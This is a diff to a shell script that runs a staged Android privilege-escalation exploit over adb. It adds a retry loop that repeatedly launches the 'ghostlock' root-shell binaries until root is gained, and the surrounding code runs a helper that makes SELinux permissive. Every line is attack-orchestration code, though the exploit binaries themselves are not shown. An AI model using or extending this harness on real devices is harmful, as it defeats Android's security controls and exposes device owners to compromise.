@@ -41,6 +41,21 @@ stage2(){ adb shell "cd /data/local/tmp && rm -f rootshell_up; nohup ./$1 > /dat
 
 boot_id(){ timeout 12 adb shell cat /proc/sys/kernel/random/boot_id 2>/dev/null | tr -d '\r'; }
 
+stage2_retry_window(){ # $1 seconds, $2 expected boot_id, $3 retry interval (s)
+  # Keep re-launching the stage-2 variant inside the window: a single
+  # attempt often misses; the phone reboots ~40 s after stage 1, so retry
+  # fast. Abort as soon as the root shell answers or the boot_id changes.
+  local i=5 d=${1:-120} iv=${3:-40}
+  while [ $i -lt "$d" ]; do
+    check_root && return 0
+    local b; b=$(boot_id)
+    if [ -n "$b" ] && [ "$b" != "$2" ]; then return 1; fi
+    if [ $((i % iv)) -eq 0 ]; then stage2 ghostlock-rootsh2; fi
+    sleep 5; i=$((i+5))
+  done
+  return 1
+}
+
 wait_window(){ # $1 seconds, $2 expected boot_id (optional)
   # Tolerate adbd going offline after the exploit: the on-device helper
   # (started pre-window) still needs the window to stay open, so do not
@@ -73,7 +88,7 @@ cycle(){
   log "stage 2 first (capable) boot=${bid:-?}"
   stage2 ghostlock-rootsh
   stage2 ghostlock-rootsh2
-  if wait_window 120 "$bid"; then
+  if stage2_retry_window 120 "$bid" 40; then
     log "capable window; stage 1 (permissive) in-window"
     adb shell 'nohup /data/local/tmp/ghostlock-selinux > /data/local/tmp/selinux.log 2>&1 &' >/dev/null 2>&1
     timeout 90 adb shell 'i=0; while [ $i -lt 60 ]; do [ -f /data/local/tmp/ghost_written ] && break; sleep 1; i=$((i+1)); done' >/dev/null 2>&1
@@ -94,7 +109,7 @@ cycle(){
   log "permissive; stage 2 (capable) boot=${bid:-?}"
   stage2 ghostlock-rootsh
   stage2 ghostlock-rootsh2
-  if wait_window 120 "$bid"; then return 0; fi
+  if stage2_retry_window 120 "$bid" 20; then return 0; fi
   return 1
 }
 
